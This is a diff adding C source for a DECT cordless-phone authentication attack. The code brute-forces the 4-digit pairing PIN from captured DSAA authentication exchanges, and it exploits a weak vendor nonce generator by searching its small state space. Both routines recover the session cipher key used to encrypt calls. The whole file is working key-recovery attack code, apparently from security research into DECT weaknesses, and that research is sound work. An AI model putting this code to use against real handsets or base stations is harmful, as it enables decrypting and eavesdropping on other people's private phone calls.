@@ -1,0 +1,116 @@
+#include "dsaa_attack.h"
+#include <stdio.h>
+#include <string.h>
+
+/* Expand an arbitrary-length PIN/AC (1..16 bytes) into 128-bit K per ETSI EN 300 175-7 */
+static void ac_to_k(const uint8_t *ac, size_t ac_len, uint8_t k[16]) {
+    memset(k, 0, 16);
+    if (!ac || ac_len == 0) return;
+    if (ac_len > 16) ac_len = 16;
+    for (size_t i = 0; i < 16; i++) {
+        k[i] = ac[i % ac_len];
+    }
+}
+
+bool dsaa_verify_ac_candidate(const uint8_t ac[16],
+                              size_t ac_len,
+                              const uint8_t rs_pairing[8],
+                              const dsaa_auth_capture_t *auth,
+                              uint8_t dck_out[DSC_KEY_BYTES],
+                              uint8_t ck_out[DSC_KEY_BYTES]) {
+    if (!ac || !rs_pairing || !auth) return false;
+
+    uint8_t k_pin[16];
+    ac_to_k(ac, ac_len, k_pin);
+
+    /* Step 1: A21(K_pin, RS_pairing) -> UAK (128-bit) */
+    uint8_t uak[16];
+    dsaa_calc(k_pin, rs_pairing, uak);
+
+    /* Step 2: A11(UAK, RS_auth) -> KS (128-bit) */
+    uint8_t ks[16];
+    dsaa_calc(uak, auth->rs, ks);
+
+    /* Step 3: A12(KS, RAND_F) -> RES1 (bytes 0..3) + DCK (bytes 4..11) */
+    uint8_t a12_out[16];
+    dsaa_calc(ks, auth->rand_f, a12_out);
+
+    if (memcmp(a12_out, auth->res1, 4) != 0) {
+        return false;
+    }
+
+    if (dck_out) memcpy(dck_out, a12_out + 4, DSC_KEY_BYTES);
+    if (ck_out)  dsc_dck_to_ck(a12_out + 4, ck_out);
+    return true;
+}
+
+bool dsaa_search_4digit_pin(const uint8_t rs_pairing[8],
+                            const dsaa_auth_capture_t *auth,
+                            char pin_out[5],
+                            uint8_t ck_out[DSC_KEY_BYTES]) {
+    if (!rs_pairing || !auth) return false;
+    uint8_t ac[16];
+    memset(ac, 0, sizeof(ac));
+
+    for (int pin = 0; pin < 10000; pin++) {
+        char buf[8];
+        snprintf(buf, sizeof(buf), "%04d", pin);
+        memcpy(ac, buf, 4);
+        if (dsaa_verify_ac_candidate(ac, 4, rs_pairing, auth, NULL, ck_out)) {
+            if (pin_out) memcpy(pin_out, buf, 5);
+            return true;
+        }
+    }
+    return false;
+}
+
+void dsaa_vendor_a_prng(uint8_t xorval, uint16_t counter, uint8_t out[8]) {
+    for (int i = 0; i < 8; i++) {
+        out[i] = (uint8_t)(((counter >> i) & 0xFFu) ^ xorval);
+    }
+}
+
+bool dsaa_is_vendor_a_prng_output(const uint8_t val[8],
+                                  uint8_t *xorval_out,
+                                  uint16_t *counter_out) {
+    if (!val) return false;
+    for (uint32_t xv = 0; xv < 256u; xv++) {
+        uint8_t b0 = (uint8_t)(val[0] ^ xv);
+        uint8_t b7 = (uint8_t)(val[7] ^ xv);
+        uint16_t cnt = (uint16_t)b0 | (uint16_t)((b7 & 0xFEu) << 7);
+        uint8_t test[8];
+        dsaa_vendor_a_prng((uint8_t)xv, cnt, test);
+        if (memcmp(test, val, 8) == 0) {
+            if (xorval_out)  *xorval_out  = (uint8_t)xv;
+            if (counter_out) *counter_out = cnt;
+            return true;
+        }
+    }
+    return false;
+}
+
+bool dsaa_search_vendor_a_prng(const uint8_t *ac,
+                               size_t ac_len,
+                               const dsaa_auth_capture_t *auth,
+                               uint8_t ck_out[DSC_KEY_BYTES],
+                               uint8_t *xorval_out,
+                               uint16_t *counter_out) {
+    if (!ac || ac_len == 0 || !auth) return false;
+    uint8_t ac_pad[16];
+    memset(ac_pad, 0, sizeof(ac_pad));
+    size_t copy_len = (ac_len > 16) ? 16 : ac_len;
+    memcpy(ac_pad, ac, copy_len);
+
+    for (uint32_t xv = 0; xv < 256u; xv++) {
+        for (uint32_t cnt = 0; cnt < 65536u; cnt++) {
+            uint8_t rs_pair[8];
+            dsaa_vendor_a_prng((uint8_t)xv, (uint16_t)cnt, rs_pair);
+            if (dsaa_verify_ac_candidate(ac_pad, copy_len, rs_pair, auth, NULL, ck_out)) {
+                if (xorval_out)  *xorval_out  = (uint8_t)xv;
+                if (counter_out) *counter_out = (uint16_t)cnt;
+                return true;
+            }
+        }
+    }
+    return false;
+}
